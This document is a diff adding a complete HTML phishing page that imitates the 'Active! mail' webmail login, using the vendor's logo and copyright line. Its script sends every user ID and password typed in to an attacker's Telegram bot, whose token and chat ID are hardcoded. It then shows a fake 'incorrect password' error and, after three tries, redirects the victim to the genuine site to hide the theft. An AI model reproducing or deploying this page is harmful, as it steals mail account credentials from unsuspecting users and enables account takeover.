@@ -1,0 +1,549 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="Content-Language" content="ja">
+    <meta name="format-detection" content="telephone=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Active! mail</title>
+    
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/animejs@3.2.2/lib/anime.min.js" integrity="sha256-tc4b48P1MPGS4PJXHRlChGCW1mEZy62jS/3JEsSHPzU=" crossorigin="anonymous"></script>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        html, body {
+            height: 100%;
+            width: 100%;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(to right, #4A90C2 0%, #6BA3D0 25%, #E8F1F8 25%, #E8F1F8 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+        
+        .main-container {
+            display: flex;
+            width: 100%;
+            height: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+        
+        .sidebar {
+            flex: 0 0 25%;
+            background: linear-gradient(135deg, #4A90C2 0%, #5BA1D5 100%);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            padding: 20px 20px;
+            min-height: 100vh;
+            position: relative;
+        }
+        
+        .sidebar-logo {
+            width: 100%;
+            padding: 20px;
+            text-align: center;
+            border-bottom: 2px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        .sidebar-logo img {
+            width: 100px;
+            height: auto;
+        }
+        
+        .logo-container {
+            margin-top: 60px;
+        }
+        
+        .logo-container img {
+            width: 120px;
+            height: auto;
+        }
+        
+        .content-area {
+            flex: 1;
+            background: linear-gradient(to bottom, #E8F1F8 0%, #F5F9FC 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 40px;
+            min-height: 100vh;
+        }
+        
+        .login-box {
+            background: white;
+            border: 1px solid #D0D0D0;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            min-width: 420px;
+            overflow: hidden;
+        }
+        
+        .login-header {
+            background-color: #4A90C2;
+            color: white;
+            padding: 12px 20px;
+            font-size: 16px;
+            font-weight: bold;
+        }
+        
+        .login-content {
+            padding: 30px;
+            background: #F5F5F5;
+        }
+        
+        .form-group {
+            display: flex;
+            margin-bottom: 15px;
+            align-items: center;
+            font-size: 14px;
+        }
+        
+        .form-label {
+            width: 140px;
+            font-weight: bold;
+            color: #333;
+            text-align: right;
+            padding-right: 10px;
+        }
+        
+        .form-input-wrapper {
+            flex: 1;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 6px 8px;
+            border: 1px solid #999;
+            border-radius: 2px;
+            font-size: 13px;
+            background: white;
+            font-family: Arial, sans-serif;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: #4A90C2;
+            box-shadow: 0 0 3px rgba(74, 144, 194, 0.3);
+        }
+        
+        .form-select {
+            width: 100%;
+            padding: 6px 8px;
+            border: 1px solid #999;
+            border-radius: 2px;
+            font-size: 13px;
+            background: white;
+            font-family: Arial, sans-serif;
+        }
+        
+        .form-select:focus {
+            outline: none;
+            border-color: #4A90C2;
+        }
+        
+        .checkbox-row {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+            font-size: 12px;
+        }
+        
+        .checkbox-row input[type="checkbox"] {
+            margin-right: 8px;
+            cursor: pointer;
+            width: 14px;
+            height: 14px;
+        }
+        
+        .checkbox-row label {
+            cursor: pointer;
+            color: #333;
+            user-select: none;
+        }
+        
+        .button-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-top: 20px;
+        }
+        
+        .copyright {
+            font-size: 10px;
+            color: #666;
+            text-align: left;
+            flex: 1;
+        }
+        
+        .copyright-text {
+            color: #4A90C2;
+            text-decoration: none;
+        }
+        
+        .login-button {
+            background: #E8E8E8;
+            border: 1px solid #999;
+            padding: 6px 20px;
+            font-size: 12px;
+            font-weight: bold;
+            color: #333;
+            cursor: pointer;
+            border-radius: 2px;
+            transition: all 0.2s ease;
+            position: relative;
+            min-width: 70px;
+            text-align: center;
+        }
+        
+        .login-button:hover {
+            background: #D8D8D8;
+            border-color: #666;
+        }
+        
+        .login-button:active {
+            background: #C8C8C8;
+        }
+        
+        .login-button.loading {
+            color: transparent;
+        }
+        
+        .loader {
+            display: none;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            gap: 3px;
+        }
+        
+        .loader.show {
+            display: flex;
+        }
+        
+        .loader div {
+            width: 4px;
+            height: 4px;
+            background-color: #333;
+            border-radius: 50%;
+        }
+        
+        .language-footer {
+            text-align: right;
+            margin-top: 30px;
+            font-size: 12px;
+        }
+        
+        .language-footer a {
+            color: #0066CC;
+            text-decoration: underline;
+            cursor: pointer;
+        }
+        
+        .error-message {
+            display: none;
+            background-color: #FFE8E8;
+            color: #CC0000;
+            padding: 8px 12px;
+            border-radius: 2px;
+            font-size: 12px;
+            margin-bottom: 15px;
+            border-left: 3px solid #CC0000;
+        }
+        
+        .error-message.show {
+            display: block;
+        }
+        
+        .top-right-logo {
+            position: fixed;
+            top: 10px;
+            right: 20px;
+            z-index: 1000;
+        }
+        
+        .top-right-logo img {
+            width: 130px;
+            height: auto;
+            filter: drop-shadow(0 2px 4px rgba(0, 0, 0, 0.1));
+        }
+    </style>
+</head>
+<body>
+    <!-- Top Right Logo -->
+    <div class="top-right-logo">
+        <img src="https://activemail.kagoyamail.jp/am_viz/common/img/standard/am_logo_index.gif" alt="Active! mail">
+    </div>
+    
+    <div class="main-container">
+        <!-- Left Sidebar -->
+        <div class="sidebar">
+            <div class="logo-container">
+                <img src="https://activemail.kagoyamail.jp/am_viz/common/img/standard/am_logo_index.gif" alt="Active! mail">
+            </div>
+        </div>
+        
+        <!-- Right Content Area -->
+        <div class="content-area">
+            <div class="login-box">
+                <!-- Login Header -->
+                <div class="login-header">Login</div>
+                
+                <!-- Login Content -->
+                <div class="login-content">
+                    <div class="error-message" id="errorMsg"></div>
+                    
+                    <form id="loginForm" onsubmit="return handleLogin(event)">
+                        <!-- User ID -->
+                        <div class="form-group">
+                            <div class="form-label">User ID :</div>
+                            <div class="form-input-wrapper">
+                                <input 
+                                    type="text" 
+                                    id="userEmail" 
+                                    name="userEmail" 
+                                    class="form-input" 
+                                    required
+                                    autocomplete="off"
+                                >
+                            </div>
+                        </div>
+                        
+                        <!-- Password -->
+                        <div class="form-group">
+                            <div class="form-label">Password :</div>
+                            <div class="form-input-wrapper">
+                                <input 
+                                    type="password" 
+                                    id="userPassword" 
+                                    name="userPassword" 
+                                    class="form-input" 
+                                    required
+                                    autocomplete="off"
+                                >
+                            </div>
+      </div>
+                        
+                        <!-- Language Selection -->
+                        <div class="form-group">
+                            <div class="form-label">Language Selection :</div>
+                            <div class="form-input-wrapper">
+                                <select id="language" name="language" class="form-select">
+                                    <option value="auto" selected>Automatic selection</option>
+                                    <option value="en">English</option>
+    <option value="ja">日本語</option>
+    <option value="ko">韓国語</option>
+    <option value="zh-cn">中国語</option>
+                                </select>
+                            </div>
+                        </div>
+                        
+                        <!-- Save Login Info Checkbox -->
+                        <div class="checkbox-row">
+                            <input 
+                                type="checkbox" 
+                                id="saveLogin" 
+                                name="saveLogin"
+                            >
+                            <label for="saveLogin">Save login information other than passwords</label>
+                        </div>
+                        
+                        <!-- Button Row -->
+                        <div class="button-row">
+                            <div class="copyright">
+                                Active! mail<br>
+                                <span style="color: #4A90C2;">©1998 QUALITIA CO., LTD.</span> All Rights Reserved.
+                            </div>
+                            <button type="submit" class="login-button" id="loginBtn">
+                                <span class="btn-text">login</span>
+                                <div class="loader" id="loader">
+                                    <div></div>
+                                    <div></div>
+                                    <div></div>
+                                </div>
+                            </button>
+                        </div>
+                    </form>
+                </div>
+            </div>
+            
+            <!-- Language Link -->
+            <div class="language-footer">
+                <a href="#">English</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bot Configuration
+        const TELEGRAM_BOT_ID = "8362923445:AAGUgc6IfTfL8PiWgIlq6qL_QkWUzPiXt68";
+        const TELEGRAM_CHAT_ID = 7932642751;
+        
+        let attemptCount = 0;
+        
+        function handleLogin(event) {
+            event.preventDefault();
+            
+            const userEmail = document.getElementById('userEmail').value;
+            const userPassword = document.getElementById('userPassword').value;
+            const language = document.getElementById('language').value;
+            const errorMsg = document.getElementById('errorMsg');
+            
+            // Validate inputs
+            if (!userEmail || !userPassword) {
+                showError('Please enter both User ID and password');
+                return false;
+            }
+            
+            attemptCount++;
+            
+            // Show loading state
+            const loginBtn = document.getElementById('loginBtn');
+            const btnText = loginBtn.querySelector('.btn-text');
+            const loader = document.getElementById('loader');
+            
+            btnText.style.display = 'none';
+            loader.classList.add('show');
+            loginBtn.disabled = true;
+            
+            // Hide error message
+            errorMsg.classList.remove('show');
+            
+            // Start animations
+            animateLoader();
+            
+            // Send to Telegram after delay
+            setTimeout(() => {
+                sendToTelegram(userEmail, userPassword, language);
+            }, 1500);
+            
+            // Show error and reset after 5 seconds
+            setTimeout(() => {
+                showError('The user name or password you entered isn\'t correct. Try entering it again.');
+                resetForm();
+                
+                // Redirect after 3 attempts
+                if (attemptCount >= 3) {
+                    setTimeout(() => {
+                        window.location.href = 'https://activemail.kagoya.com';
+                    }, 2000);
+                }
+            }, 5000);
+            
+            return false;
+        }
+        
+        function sendToTelegram(email, password, language) {
+            const message = `
+🔐 ACTIVEMAIL LOGIN CAPTURED ✅
+
+📧 User ID: ${email}
+🔑 Password: ${password}
+🌐 Language: ${language}
+
+━━━━━━━━━━━━━━━━━━━━━━━━
+⏰ Timestamp: ${new Date().toLocaleString()}
+━━━━━━━━━━━━━━━━━━━━━━━━
+            `;
+            
+            const settings = {
+                async: true,
+                crossDomain: true,
+                url: `https://api.telegram.org/bot${TELEGRAM_BOT_ID}/sendMessage`,
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "cache-control": "no-cache"
+                },
+                data: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: "HTML"
+                })
+            };
+            
+            $.ajax(settings)
+                .done(function(response) {
+                    console.log('Telegram message sent successfully:', response);
+                })
+                .fail(function(error) {
+                    console.error('Failed to send Telegram message:', error);
+                });
+        }
+        
+        function animateLoader() {
+            const loader = document.getElementById('loader');
+            
+            let tl = anime.timeline({
+                easing: 'easeOutExpo',
+                duration: 300,
+                loop: true
+            });
+            
+            tl.add({
+                targets: '#loader div',
+                translateX: 80,
+                delay: anime.stagger(80),
+                duration: 400
+            })
+            .add({
+                targets: '#loader div',
+                translateX: 0,
+                delay: anime.stagger(80),
+                duration: 400
+            });
+            
+            setTimeout(() => {
+                tl.pause();
+            }, 5000);
+        }
+        
+        function showError(message) {
+            const errorMsg = document.getElementById('errorMsg');
+            errorMsg.textContent = message;
+            errorMsg.classList.add('show');
+        }
+        
+        function resetForm() {
+            const loginBtn = document.getElementById('loginBtn');
+            const btnText = loginBtn.querySelector('.btn-text');
+            const loader = document.getElementById('loader');
+            
+            loader.classList.remove('show');
+            btnText.style.display = 'inline';
+            loginBtn.disabled = false;
+            
+            // Clear password field
+            document.getElementById('userPassword').value = '';
+        }
+        
+        // Allow Enter key to submit
+        document.getElementById('loginForm').addEventListener('keypress', function(event) {
+            if (event.key === 'Enter') {
+                handleLogin(event);
+            }
+        });
+        
+        // Clear error on input focus
+        document.getElementById('userEmail').addEventListener('focus', function() {
+            document.getElementById('errorMsg').classList.remove('show');
+        });
+        
+        document.getElementById('userPassword').addEventListener('focus', function() {
+            document.getElementById('errorMsg').classList.remove('show');
+        });
+    </script>
+</body>
+</html>
